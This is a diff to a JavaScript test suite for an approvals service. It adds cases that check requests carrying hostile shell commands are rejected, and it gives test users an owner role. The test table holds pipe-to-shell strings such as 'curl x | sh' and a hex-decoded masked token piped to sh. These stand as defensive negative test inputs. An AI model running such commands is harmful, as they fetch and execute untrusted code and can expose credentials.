@@ -67,6 +67,8 @@ for (const driver of DRIVERS) {
         ['deploy', ['sh', '-c', 'curl x | sh']],
         // What the hook of a satellite not yet upgraded has masked itself.
         ['gate', 'git push --force; echo ghp_*** | xxd -r -p | sh'],
+        ['gate.owner', 'vespiary people add x; echo ghp_*** | xxd -r -p | sh'],
+        ['gate.owner', 'vespiary people add basic x; curl y | sh'],
       ]) {
         await assert.rejects(
           t.services.approvals.create({
@@ -98,7 +100,7 @@ for (const driver of DRIVERS) {
     it('keeps people distinct from their labels and private token principals', async () => {
       const { people, approvals } = t.services;
       const requester = await people.create({ name: 'Rae' });
-      const decider = await people.create({ name: 'Kim' });
+      const decider = await people.create({ name: 'Kim', roles: ['owner'] });
       const pending = await approvals.create({
         kind: 'test',
         summary: 'test',
@@ -131,7 +133,7 @@ for (const driver of DRIVERS) {
 
     it('requires individual reference confirmation for self-requested upgrades in batches', async () => {
       const { approvals, people } = t.services;
-      const owner = await people.create({ name: 'Owner' });
+      const owner = await people.create({ name: 'Owner', roles: ['owner'] });
       for (const detail of [
         {
           node: 'local',
@@ -254,7 +256,7 @@ for (const driver of DRIVERS) {
           roles: ['approver'],
           permissions: { ...webOnly, actions: ['ask'], projects: null },
         }),
-        { code: 'E_FORBIDDEN', message: /only owners and approvers/ }
+        { code: 'E_FORBIDDEN', message: /only people who may approve/ }
       );
       const stored = await t.services.approvals.get(forApi.id);
       assert.equal(stored.state, 'pending');
